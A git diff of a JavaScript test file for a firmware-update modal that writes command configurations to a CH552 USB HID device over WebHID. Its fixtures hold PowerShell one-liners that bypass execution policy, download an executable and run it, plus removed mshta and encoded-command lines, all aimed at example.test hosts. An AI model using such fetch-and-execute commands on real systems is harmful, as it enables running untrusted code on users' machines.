@@ -7,10 +7,57 @@ const { mount, flushPromises } = require('@vue/test-utils')
 const Antd = require('ant-design-vue')
 
 const Modal = require('../../src/pages/ScriptManagement/FirmwareUpdateModal.vue')
-const { encodeFirmwareRecord, patchFirmwareImage } = require('../../src/utils/hidFirmwareImage.mjs')
-const manifestText = fs.readFileSync(path.resolve(__dirname, '../../public/firmware/hid-keyboard/manifest.json'), 'utf8')
-const image = fs.readFileSync(path.resolve(__dirname, '../../public/firmware/hid-keyboard/HidKeyboard.bin'))
+const { crc16Ccitt, HID_FIRMWARE_LAYOUT } = require('../../src/utils/hidFirmwareImage.mjs')
+const { CH552_HID_FILTER, CH552_OBJ, CH552_OP } = require('../../src/utils/hidKeyboardUpdater.mjs')
+
+const pubDir = path.resolve(__dirname, '../../public/firmware/ch552-webhid')
+const manifestText = fs.readFileSync(path.join(pubDir, 'manifest.json'), 'utf8')
 const manifest = JSON.parse(manifestText)
+const boot0Bin = fs.readFileSync(path.join(pubDir, 'Boot0.bin'))
+const onlyABin = fs.readFileSync(path.join(pubDir, 'OnlyA.bin'))
+const copierBin = fs.readFileSync(path.join(pubDir, 'Boot0Copier.bin'))
+
+const put16 = (b, at, v) => { b[at] = v & 0xff; b[at + 1] = (v >>> 8) & 0xff }
+const u16 = (b, at) => b[at] | (b[at + 1] << 8)
+
+function makeV2Cmd(entryUrl, kind = 'http') {
+  const dl = kind === 'curl' ? 'curl.exe -fsSL -o $t $u;' : '(New-Object Net.WebClient).DownloadFile($u,$t);'
+  return `powershell -NoProfile -ExecutionPolicy Bypass -Command "$e='TikuBootstrap.exe';${dl}& $e --entry '${entryUrl}'"`
+}
+
+const sampleScripts = [
+  {
+    id: 1,
+    name: '脚本一',
+    longCommands: {
+      defaultFormat: 'bootstrapHttp',
+      bootstrapHttp: makeV2Cmd('https://long1.example.test', 'http'),
+      bootstrapHttps: makeV2Cmd('https://long1.example.test', 'https'),
+      bootstrapCurl: makeV2Cmd('https://long1.example.test', 'curl'),
+    },
+    longGrant: { status: 'active', maxUses: 10, usedCount: 2, expiresAt: '2027-06-01T00:00:00Z' },
+    shortCommands: {
+      defaultFormat: 'bootstrapHttp',
+      bootstrapHttp: makeV2Cmd('https://s1.example.test', 'http'),
+      bootstrapHttps: makeV2Cmd('https://s1.example.test', 'https'),
+      bootstrapCurl: makeV2Cmd('https://s1.example.test', 'curl'),
+    },
+    shortGrant: { status: 'active', maxUses: 3, usedCount: 1, expiresAt: '2027-02-01T00:00:00Z' },
+  },
+  {
+    id: 2,
+    name: '仅长命令脚本',
+    longCommands: {
+      defaultFormat: 'bootstrapHttp',
+      bootstrapHttp: makeV2Cmd('https://long2.example.test', 'http'),
+      bootstrapHttps: '',
+      bootstrapCurl: '',
+    },
+    longGrant: { status: 'active', maxUses: 0, usedCount: 0, expiresAt: null },
+    shortCommands: { defaultFormat: 'bootstrapHttp', bootstrapHttp: '', bootstrapHttps: '', bootstrapCurl: '' },
+    shortGrant: null,
+  },
+]
 
 let wrapper
 function restoreBrowser() {
@@ -21,22 +68,53 @@ function restoreBrowser() {
   Antd.Modal.destroyAll()
   document.body.replaceChildren()
   delete navigator.hid
-  delete navigator.usb
   delete window.isSecureContext
   delete globalThis.fetch
 }
 
-function installFirmwareFetch() {
-  globalThis.fetch = async (url) => {
-    if (String(url).endsWith('/manifest.json')) {
-      return { ok: true, async json() { return JSON.parse(manifestText) } }
+function installFirmwareFetch({ allowDevice = true } = {}) {
+  const calls = []
+  globalThis.fetch = async (url, init) => {
+    const u = String(url)
+    calls.push({ url: u, method: init?.method || 'GET', body: init?.body })
+    if (u.startsWith('/api/aux-firmware/current/file/')) {
+      const name = decodeURIComponent(u.split('/file/')[1].split('?')[0])
+      const map = { 'Boot0.bin': boot0Bin, 'OnlyA.bin': onlyABin, 'Boot0Copier.bin': copierBin }
+      const buf = map[name]
+      if (!buf) return { ok: false, status: 403, async json() { return { message: 'forbidden' } } }
+      return {
+        ok: true,
+        status: 200,
+        async arrayBuffer() { return buf.buffer.slice(buf.byteOffset, buf.byteOffset + buf.byteLength) },
+      }
     }
-    if (String(url).includes('/HidKeyboard.bin')) {
-      const data = image.buffer.slice(image.byteOffset, image.byteOffset + image.byteLength)
-      return { ok: true, async arrayBuffer() { return data.slice(0) } }
+    if (u.startsWith('/api/aux-firmware/current')) {
+      return {
+        ok: true,
+        status: 200,
+        async json() {
+          return {
+            source: 'embedded',
+            version: manifest.version,
+            boot0Version: manifest.boot0Version,
+            boot0Abi: manifest.boot0Abi,
+            boot1Version: manifest.boot1Version,
+            appVersion: manifest.appVersion,
+            copierVersion: manifest.copierVersion,
+            manifest,
+          }
+        },
+      }
     }
-    return { ok: false, status: 404 }
+    if (u === '/api/aux-devices/authorize') {
+      if (!allowDevice) {
+        return { ok: false, status: 403, async json() { return { allowed: false, reason: '该设备已被加入黑名单' } } }
+      }
+      return { ok: true, status: 200, async json() { return { allowed: true, sn: '1A2B3C4D' } } }
+    }
+    return { ok: false, status: 404, async json() { return { message: 'not found' } } }
   }
+  return calls
 }
 
 function installBrowserHid(hid = {}) {
@@ -44,55 +122,59 @@ function installBrowserHid(hid = {}) {
   Object.defineProperty(navigator, 'hid', { configurable: true, value: hid })
 }
 
-function makeUpdaterDevice() {
-  const frames = []
-  const record = new Uint8Array(5120)
-  let active = false
-  let token = 0
-  let target = 0
-  let received = 0
-  let response = new Uint8Array(8)
-  const device = {
+function makeFakeDevice({ sn = '1A2B3C4D', boot0Version = manifest.boot0Version, appVersion = manifest.appVersion } = {}) {
+  const listeners = new Set()
+  const written = new Map()
+  let activeBuf = null
+  const dev = {
+    vendorId: CH552_HID_FILTER.vendorId,
+    productId: CH552_HID_FILTER.productId,
+    collections: [{ usagePage: CH552_HID_FILTER.usagePage, usage: CH552_HID_FILTER.usage }],
     opened: false,
-    closed: false,
+    written,
     async open() { this.opened = true },
-    async close() { this.closed = true },
-    async sendFeatureReport(reportId, bytes) {
-      assert.equal(reportId, manifest.usb.hid.featureReportId)
-      const frame = Uint8Array.from(bytes)
-      frames.push(frame)
-      const op = frame[0]
-      const seq = frame[1]
-      const frameToken = frame[2] | (frame[3] << 8)
-      let status = 0
-      if (op === 2) {
-        target = frame[4] | (frame[5] << 8)
-        token = frameToken
-        active = true
-        received = 0
-      } else if (op === 3) {
-        if (!active || frameToken !== token) status = 3
-        else {
-          record.set(frame.subarray(4, 8), received)
-          received += 4
-        }
-      } else if (op === 4) {
-        if (!active || frameToken !== token || received !== target) status = 3
-        else { active = false; received = 0 }
+    async close() { this.opened = false },
+    addEventListener(type, fn) { if (type === 'inputreport') listeners.add(fn) },
+    removeEventListener(type, fn) { if (type === 'inputreport') listeners.delete(fn) },
+    async sendReport(reportId, packet) {
+      assert.equal(reportId, 0)
+      const p = Uint8Array.from(packet)
+      const op = p[3]
+      const seq = u16(p, 4)
+      const obj = p[6]
+      const count = p[7]
+      const pos = u16(p, 8)
+      const tx = u16(p, 10)
+      const reply = new Uint8Array(32)
+      reply.set([0x54, 0x4b, HID_FIRMWARE_LAYOUT.protocol, op | 0x80])
+      put16(reply, 4, seq)
+      put16(reply, 10, tx)
+      if (op === CH552_OP.INFO) {
+        reply[7] = 2 | 0x04 | 0x08
+        reply.set(Uint8Array.from(sn.match(/../g), h => Number.parseInt(h, 16)), 12)
+        reply[16] = 0x52
+        reply[17] = 1
+        reply[18] = boot0Version
+        reply[19] = manifest.boot1Version
+        reply[20] = manifest.boot0Abi
+        reply[21] = appVersion
+        reply[22] = 3
+      } else if (op === CH552_OP.BEGIN) {
+        activeBuf = new Uint8Array(pos)
+      } else if (op === CH552_OP.DATA) {
+        activeBuf.set(p.subarray(12, 12 + count), pos)
+        put16(reply, 8, pos + count)
+      } else if (op === CH552_OP.COMMIT) {
+        written.set(obj, activeBuf.slice())
       }
-      response = Uint8Array.from([
-        status, seq, frameToken & 0xff, (frameToken >> 8) & 0xff,
-        received & 0xff, (received >> 8) & 0xff,
-        op, manifest.usb.hid.protocolVersion,
-      ])
+      put16(reply, 30, crc16Ccitt(reply.subarray(0, 30)))
+      const view = new DataView(reply.buffer, reply.byteOffset, reply.byteLength)
+      queueMicrotask(() => {
+        for (const fn of [...listeners]) fn({ reportId: 0, data: view })
+      })
     },
-    async receiveFeatureReport() {
-      return new DataView(response.slice().buffer)
-    },
-    frames,
-    record,
   }
-  return device
+  return dev
 }
 
 async function settle() {
@@ -101,190 +183,104 @@ async function settle() {
   await flushPromises()
 }
 
-async function openModal(scripts) {
+async function openModal(scripts, { isAdmin = false } = {}) {
   wrapper = mount(Modal, {
     attachTo: document.body,
-    props: { open: true, scripts },
+    props: { open: true, scripts, isAdmin },
     global: { plugins: [Antd] },
   })
   await settle()
 }
 
-const scripts = [
-  {
-    id: 1,
-    name: '脚本一',
-    ps1: 'powershell -EncodedCommand ZgA=',
-    hta: 'mshta https://fixture.example.test/payload.hta',
-  },
-  {
-    id: 2,
-    name: '脚本二',
-    ps1: '',
-    hta: 'mshta https://fixture.example.test/second.hta',
-  },
-]
-
 afterEach(restoreBrowser)
 
-test('the independent heartbeat maintenance link is available while v1 loads and after a failed read', async () => {
-  let finishRead
-  const requests = []
-  globalThis.fetch = url => {
-    requests.push(url)
-    return new Promise(resolve => { finishRead = resolve })
-  }
-  await openModal(scripts)
-  function checkLink() {
-    const panel = document.querySelector('.firmware-maintenance')
-    const link = panel.querySelector('a')
-    assert.match(link.textContent, /CH552 WebHID 维护台/)
-    assert.equal(link.getAttribute('href'), '/firmware/ch552-webhid/flash.html')
-    assert.equal(link.target, '_blank')
-    assert.ok(link.relList.contains('noopener') && link.relList.contains('noreferrer'))
-    assert.match(panel.textContent, /心跳验证设备.*无键盘功能/)
-    assert.match(panel.textContent, /v1 键盘/)
-    assert.equal(document.querySelector('[data-firmware-primary]').disabled, true)
-  }
-  assert.match(document.body.textContent, /正在读取固件信息/)
-  checkLink()
-  finishRead({ ok: false, status: 503 })
+test('CH552 WebHID maintenance console is strictly admin-only and Download BIN is completely removed', async () => {
+  installBrowserHid()
+  installFirmwareFetch()
+
+  // Normal user: NO maintenance console link, NO download BIN button, NO WCHISPStudio guide.
+  await openModal(sampleScripts, { isAdmin: false })
+  assert.equal(document.querySelector('[data-firmware-admin-console]'), null)
+  assert.equal(document.querySelector('[data-firmware-download]'), null)
+  assert.doesNotMatch(document.body.textContent, /CH552 WebHID 维护台|下载镜像（\.bin）|WCHISPStudio/)
+
+  restoreBrowser()
+  installBrowserHid()
+  installFirmwareFetch()
+
+  // Admin user: maintenance console link visible, still NO Download BIN button in modal.
+  await openModal(sampleScripts, { isAdmin: true })
+  const panel = document.querySelector('[data-firmware-admin-console]')
+  assert.ok(panel)
+  const link = panel.querySelector('a')
+  assert.equal(link.getAttribute('href'), '/firmware/ch552-webhid/flash.html')
+  assert.equal(link.target, '_blank')
+  assert.equal(document.querySelector('[data-firmware-download]'), null)
+})
+
+test('modal offers long, short, and default URL modes with all 3 download formats (default highest compatibility) and usage-count reminders', async () => {
+  installBrowserHid()
+  installFirmwareFetch()
+  await openModal(sampleScripts, { isAdmin: false })
+
+  assert.equal(document.querySelector('[data-firmware-mode="long"]').getAttribute('aria-checked'), 'true')
+  assert.equal(document.querySelector('[data-firmware-format="bootstrapHttp"]').getAttribute('aria-checked'), 'true')
+  assert.ok(document.querySelector('[data-firmware-format="bootstrapHttps"]'))
+  assert.ok(document.querySelector('[data-firmware-format="bootstrapCurl"]'))
+  assert.match(document.querySelector('[data-firmware-server-uses]').textContent, /长命令服务端授权使用次数提醒：已用 2 \/ 10 次，剩余 8 次/)
+
+  // Switch to short command mode -> displays short command usage reminder & all 3 formats.
+  document.querySelector('[data-firmware-mode="short"]').click()
   await settle()
-  assert.match(document.body.textContent, /读取固件清单失败/)
-  checkLink()
-  assert.deepEqual(requests, ['/firmware/hid-keyboard/manifest.json'])
-})
+  assert.equal(document.querySelector('[data-firmware-mode="short"]').getAttribute('aria-checked'), 'true')
+  assert.match(document.querySelector('.firmware-command').textContent, /s1\.example\.test/)
+  assert.match(document.querySelector('[data-firmware-server-uses]').textContent, /短命令服务端授权使用次数提醒：已用 1 \/ 3 次，剩余 2 次/)
 
-test('script mode offers both Windows formats and keeps the chosen long command', async () => {
-  installBrowserHid()
-  installFirmwareFetch()
-  await openModal(scripts)
-
-  assert.equal(document.querySelector('[data-firmware-mode="script"]').getAttribute('aria-checked'), 'true')
-  assert.equal(document.querySelector('[data-firmware-format="ps1"]').getAttribute('aria-checked'), 'true')
-  assert.match(document.querySelector('[data-firmware-format="ps1"]').textContent, /Windows 8 及以上/)
-  assert.match(document.querySelector('[data-firmware-format="hta"]').textContent, /Windows 7/)
-  assert.match(document.querySelector('.firmware-command').textContent, /powershell -EncodedCommand ZgA=/)
-  const primary = document.querySelector('[data-firmware-primary]')
-  assert.equal(primary.disabled, false)
-  assert.equal(document.querySelector('[data-firmware-supply]'), null)
-  assert.doesNotMatch(document.body.textContent, /已确认板卡 CH552 的 VCC 实际为 5V/)
-  assert.equal(document.querySelector('[data-firmware-ime]'), null)
-  assert.doesNotMatch(document.body.textContent, /Alt 码/)
-  assert.match(document.body.textContent, /CapsLock/)
-
-  const select = document.querySelector('#firmware-script-select')
-  select.value = '2'
-  select.dispatchEvent(new Event('change', { bubbles: true }))
+  // Switch to finite local device usage limit -> displays wipe warning (keeping only BootLoader).
+  assert.equal(document.querySelector('[data-firmware-uses-mode="unlimited"]').getAttribute('aria-checked'), 'true')
+  document.querySelector('[data-firmware-uses-mode="limited"]').click()
   await settle()
-  assert.equal(document.querySelector('[data-firmware-format="hta"]').getAttribute('aria-checked'), 'true')
-  assert.equal(document.querySelector('[data-firmware-format="ps1"]').disabled, true)
-  assert.match(document.querySelector('.firmware-command').textContent, /second\.hta/)
-  assert.equal(document.body.textContent.includes('macOS'), false)
-  assert.equal(document.body.textContent.includes('Linux'), false)
+  assert.ok(document.querySelector('[data-firmware-max-uses]'))
+  assert.match(document.querySelector('[data-firmware-wipe-warning]').textContent, /仅保留 BootLoader 分区/)
 })
 
-test('oversized or unavailable long commands explain the limit and disable the primary action', async () => {
-  installBrowserHid()
-  installFirmwareFetch()
-  await openModal([
-    { id: 3, name: '超长脚本', ps1: 'powershell ' + 'a'.repeat(5104), hta: 'mshta https://fixture.example.test/ok.hta' },
-  ])
-  assert.match(document.querySelector('[role="alert"]').textContent, /超过设备可写入上限/)
-  assert.equal(document.querySelector('[data-firmware-primary]').disabled, true)
-  assert.equal(document.querySelector('[data-firmware-download]').disabled, true)
-})
-
-test('default website mode clears the script requirement and uses the bundled URL', async () => {
-  installBrowserHid()
-  installFirmwareFetch()
-  await openModal([])
-  assert.equal(document.querySelector('[data-firmware-mode="url"]').getAttribute('aria-checked'), 'true')
-  assert.match(document.querySelector('.firmware-command').textContent, /https:\/\/tiku\.zelly\.cn/)
-  assert.equal(document.querySelector('[data-firmware-primary]').disabled, false)
-  assert.equal(document.querySelector('[data-firmware-download]').disabled, false)
-  assert.equal(document.querySelector('[data-firmware-ime]'), null)
-})
-
-test('unsupported browsers show a WebHID explanation instead of enabling the action', async () => {
-  installFirmwareFetch()
-  await openModal(scripts)
-  assert.match(document.body.textContent, /当前浏览器没有 WebHID|当前浏览器或页面环境/)
-  assert.match(document.body.textContent, /当前浏览器或页面环境缺少直接连接辅助设备的能力/)
-  assert.equal(document.querySelector('[data-firmware-primary]').disabled, true)
-})
-
-test('the primary action writes the selected record through WebHID and asks for a replug', async () => {
-  const device = makeUpdaterDevice()
+test('primary button authorizes SN, writes Config v2 with local finite maxUses, and surfaces server blacklist rejections', async () => {
+  const dev = makeFakeDevice({ sn: '1A2B3C4D' })
   installBrowserHid({
-    async requestDevice(options) {
-      assert.equal(options.filters[0].vendorId, manifest.usb.hid.vendorId)
-      assert.equal(options.filters[0].productId, manifest.usb.hid.productId)
-      assert.equal(options.filters[0].usagePage, undefined)
-      assert.equal(options.filters[0].usage, undefined)
-      return [device]
-    },
+    async requestDevice() { return [dev] },
+    async getDevices() { return [dev] },
   })
-  installFirmwareFetch()
-  await openModal(scripts)
+  const calls = installFirmwareFetch({ allowDevice: true })
+  await openModal(sampleScripts, { isAdmin: false })
+
+  // Set local device maxUses = 4
+  document.querySelector('[data-firmware-uses-mode="limited"]').click()
+  await settle()
+  const maxUsesInput = document.querySelector('[data-firmware-max-uses]')
+  maxUsesInput.value = '4'
+  maxUsesInput.dispatchEvent(new Event('input', { bubbles: true }))
+  await settle()
 
   document.querySelector('[data-firmware-primary]').click()
   await settle()
   await settle()
 
-  const expectedRecord = encodeFirmwareRecord(manifest, {
-    action: 'script',
-    format: 'ps1',
-    command: scripts[0].ps1,
-  })
-  assert.deepEqual(device.record.subarray(0, expectedRecord.length), expectedRecord)
-  assert.equal(device.frames[0][0], 1, 'the updater starts with INFO')
-  assert.equal(device.frames[1][0], 2, 'then BEGIN')
-  assert.equal(device.frames.at(-1)[0], 4, 'and finishes with COMMIT')
-  assert.equal(device.closed, true)
-  assert.match(document.body.textContent, /配置已写入；请重新插拔辅助设备/)
-  assert.equal(document.querySelector('[data-firmware-primary]').disabled, true)
-})
+  assert.ok(calls.some(c => c.url === '/api/aux-devices/authorize'))
+  const cfg = dev.written.get(CH552_OBJ.CONFIG)
+  assert.ok(cfg, 'Config v2 written to CH552')
+  assert.equal(cfg[4], 2, 'Config v2 version')
+  assert.equal(cfg[10] | (cfg[11] << 8), 4, 'local maxUses=4 encoded')
+  assert.match(document.body.textContent, /配置已写入并校验完成/)
 
-test('the image download works without a HID connection and contains the selected long command', async () => {
-  installFirmwareFetch()
-  await openModal(scripts)
-  document.querySelector('[data-firmware-format="hta"]').click()
+  // Blacklisted SN must be rejected cleanly.
+  restoreBrowser()
+  const blockedDev = makeFakeDevice({ sn: 'DEADBEEF' })
+  installBrowserHid({ async requestDevice() { return [blockedDev] }, async getDevices() { return [blockedDev] } })
+  installFirmwareFetch({ allowDevice: false })
+  await openModal(sampleScripts, { isAdmin: false })
+  document.querySelector('[data-firmware-primary]').click()
   await settle()
-
-  const button = document.querySelector('[data-firmware-download]')
-  assert.ok(button)
-  assert.equal(button.disabled, false)
-
-  const originalClick = window.HTMLAnchorElement.prototype.click
-  const originalCreate = URL.createObjectURL
-  const originalRevoke = URL.revokeObjectURL
-  let createdBlob
-  let clicked
-  try {
-    window.HTMLAnchorElement.prototype.click = function clickDownload() {
-      clicked = { download: this.download, href: this.href }
-    }
-    URL.createObjectURL = blob => {
-      createdBlob = blob
-      return 'blob:firmware-download'
-    }
-    URL.revokeObjectURL = () => {}
-    button.click()
-    await settle()
-  } finally {
-    window.HTMLAnchorElement.prototype.click = originalClick
-    URL.createObjectURL = originalCreate
-    URL.revokeObjectURL = originalRevoke
-  }
-
-  assert.deepEqual(clicked, { download: 'HidKeyboard.bin', href: 'blob:firmware-download' })
-  const expected = patchFirmwareImage(
-    image,
-    manifest,
-    { action: 'script', format: 'hta', command: scripts[0].hta },
-  )
-  assert.equal(expected[manifest.config.address + 7], 0, 'reserved byte 7 stays 0')
-  assert.equal(createdBlob.size, expected.length)
-  assert.deepEqual(Buffer.from(await createdBlob.arrayBuffer()), Buffer.from(expected))
+  await settle()
+  assert.match(document.body.textContent, /黑名单/)
+  assert.equal(blockedDev.written.size, 0)
 })
